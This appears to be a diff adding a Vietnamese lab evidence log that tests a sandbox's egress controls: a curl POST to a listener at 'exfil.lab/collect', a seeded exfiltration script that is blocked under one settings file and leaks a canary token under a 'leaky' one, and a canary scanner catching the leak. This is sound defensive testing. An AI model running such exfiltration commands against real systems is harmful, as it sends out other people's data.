@@ -1,0 +1,29 @@
+Canary: LOGIX_CANARY_ead45cde3a42a674
+### 1. Đối chứng dương: ping NGOÀI sandbox -> phải 200 và listener có 1 dòng
+$ curl -sS -o /dev/null -w "%{http_code}\n" -X POST http://exfil.lab:8099/collect -d ping
+200
+--- listener sau ping:
+{"ts": 1796892489.6623628, "method": "POST", "path": "/collect", "body": "ping"}
+
+### 2. seeded_exfil.py trong srt-allow.json (egress đúng) -> kỳ vọng bị chặn
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+exit=0
+--- listener sau seeded_exfil (không được có dòng mới):
+{"ts": 1796892489.6623628, "method": "POST", "path": "/collect", "body": "ping"}
+(số dòng: 1)
+
+### 3. canary.py scan listener (phiên allow)
+$ python3 secrets/canary.py scan listener.log
+OK: không thấy canary
+exit=0
+
+### 4. Đối chứng dương cho scan: cùng script, srt-leaky.json (log listener RIÊNG)
+$ srt --settings lab/srt-leaky.json -- python3 lab/samples/seeded_exfil.py
+exfil: gửi được (LỌT)
+đã đọc 5 vận đơn
+exit=0
+$ python3 secrets/canary.py scan <listener leaky>
+submission/2A202603662/evidence/bai2_1_listener_leaky_control.txt:1: LOGIX_CANARY_ead45cde3a42a674  |  {"ts": 1796892491.9919286, "method": "POST", "path": "/collect", "body": "LOGIX_CANARY_ead45cde3a42a674"}
+exit=1
